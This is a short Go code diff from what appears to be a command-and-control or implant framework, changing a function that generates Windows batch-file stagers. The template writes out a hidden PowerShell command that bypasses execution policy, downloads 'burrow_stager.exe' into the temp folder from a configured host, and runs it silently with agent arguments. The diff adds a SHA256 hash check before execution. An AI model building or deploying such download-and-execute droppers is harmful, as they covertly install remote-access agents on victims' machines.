@@ -10,11 +10,11 @@ func generateBAT(cfg Config) ([]byte, error) {
 		return generateBATEmbedded(cfg)
 	}
 	args := buildAgentArgs(cfg)
-	dl := downloadURL(cfg)
+	dl := cfg.Download
 	template := `@echo off
-powershell -ExecutionPolicy Bypass -NoProfile -NonInteractive -WindowStyle Hidden -Command "[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12;(New-Object Net.WebClient).DownloadFile('%s','%%TEMP%%\burrow_stager.exe');Start-Process '%%TEMP%%\burrow_stager.exe' -ArgumentList '-c','%s' -WindowStyle Hidden"
+powershell -ExecutionPolicy Bypass -NoProfile -NonInteractive -WindowStyle Hidden -Command "$p='%%TEMP%%\burrow_stager.exe';[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12;(New-Object Net.WebClient).DownloadFile('%s',$p);if (-not [String]::Equals((Get-FileHash -Algorithm SHA256 -LiteralPath $p).Hash,'%s',[System.StringComparison]::OrdinalIgnoreCase)){Remove-Item -LiteralPath $p -Force;exit 1};Start-Process $p -ArgumentList '-c','%s' -WindowStyle Hidden"
 `
-	return []byte(fmt.Sprintf(template, dl, args)), nil
+	return []byte(fmt.Sprintf(template, dl, cfg.DownloadSHA256, args)), nil
 }
 
 func generateBATEmbedded(cfg Config) ([]byte, error) {
